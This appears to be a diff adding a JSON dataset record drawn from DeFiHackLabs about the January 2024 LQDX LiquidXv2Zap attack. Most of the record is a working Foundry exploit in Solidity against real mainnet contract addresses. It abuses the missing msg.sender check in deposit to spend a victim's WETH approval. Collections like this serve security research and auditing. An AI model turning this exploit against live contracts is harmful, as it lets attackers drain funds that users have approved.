@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240101_lqdxalert",
+  "slug": "lqdxalert_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "LQDX_alert",
+  "attack_date": "2024-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "LQDX LiquidXv2Zap Contract : https:etherscan.io/address/0x364f17a23ae4350319b7491224d10df5796190bc#codeL490",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\n\n// @Info\n// LQDX LiquidXv2Zap Contract : https://etherscan.io/address/0x364f17a23ae4350319b7491224d10df5796190bc#codeL490\n\n// @NewsTrack\n// SlowMist : https://twitter.com/SlowMist_Team/status/1744972012865671452\n\n// Note: the problem lies in the `deposit` function where there is no check that the `account` should be `msg.sender`, thus `account`'s approval on the `zap` can be spent to buy tokens and add liquidity.\n\ninterface ILiquidXv2Zap {\n    struct swapRouter {\n        string platform;\n        address tokenIn;\n        address tokenOut;\n        uint256 amountOutMin;\n        uint256 meta; // fee, flag(stable), 0=v2\n        uint256 percent;\n    }\n\n    struct swapLine {\n        swapRouter[] swaps;\n    }\n\n    struct swapBlock {\n        swapLine[] lines;\n    }\n\n    struct swapPath {\n        swapBlock[] path;\n    }\n\n    function deposit(\n        address account,\n        address token,\n        address tokenM,\n        swapPath calldata path,\n        address token0,\n        address token1,\n        uint256[3] calldata amount,\n        uint256 basketId\n    ) external payable returns (uint256);\n}\n\ninterface IERC20 {\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n    function allowance(address owner, address spender) external view returns (uint256);\n    function approve(address spender, uint256 value) external returns (bool);\n}\n\ninterface ILiquidXv2Pair {\n    function token0() external view returns (address);\n    function token1() external view returns (address);\n    function getReserves() external view returns (uint112 reserve0, uint112 reserve1, uint32 blockTimestampLast);\n}\n\ncontract Exploit is Test {\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IERC20 LQDX = IERC20(0x872952d3c1Caf944852c5ADDa65633F1Ef218A26);\n    ILiquidXv2Zap zap = ILiquidXv2Zap(0x364f17A23AE4350319b7491224d10dF5796190bC);\n    ILiquidXv2Pair WETH_LQDX_pair = ILiquidXv2Pair(0x1884C3D0ac1A3ACF0698b2a19866cee4cE27c31A);\n\n    address victim = address(0x1);\n    address attacker = address(0xbad);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_165_893);\n        vm.deal(victim, 1 ether);\n        vm.deal(attacker, 1 ether);\n        deal(address(WETH), victim, 10 ether); // the approved funds to be stolen\n        emit log_named_uint(\"victim WETH balance (ether) before attack\", (WETH.balanceOf(victim)) / 1 ether);\n        vm.prank(victim);\n        WETH.approve(address(zap), 10 ether);\n        emit log_named_uint(\"victim approved on zap contract (ether)\", (WETH.allowance(victim, address(zap))) / 1 ether);\n    }\n\n    function testExploit() public {\n        vm.startPrank(attacker);\n        (uint112 lqdx_before, uint112 weth_before,) = WETH_LQDX_pair.getReserves();\n        emit log_named_uint(\"before attack, LQDX in the pool\", lqdx_before / 1 ether);\n        emit log_named_uint(\"before attack, WETH in the pool\", weth_before / 1 ether);\n\n        // attack starts here\n        ILiquidXv2Zap.swapBlock[] memory path;\n        uint256[3] memory amounts = [WETH.allowance(victim, address(zap)), 0, 0];\n        zap.deposit(\n            victim,\n            address(WETH),\n            address(WETH),\n            ILiquidXv2Zap.swapPath({path: path}),\n            address(WETH),\n            address(LQDX),\n            amounts,\n            0\n        );\n\n        (uint112 lqdx_after, uint112 weth_after,) = WETH_LQDX_pair.getReserves();\n        emit log_named_uint(\"after attack, LQDX in the pool\", lqdx_after / 1 ether);\n        emit log_named_uint(\"after attack, WETH in the pool\", weth_after / 1 ether);\n        emit log_named_uint(\"victim WETH balance (ether) after attack\", (WETH.balanceOf(victim)) / 1 ether);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-01/LQDX_alert_exp.sol",
+    "is_unlisted": true
+  }
+}
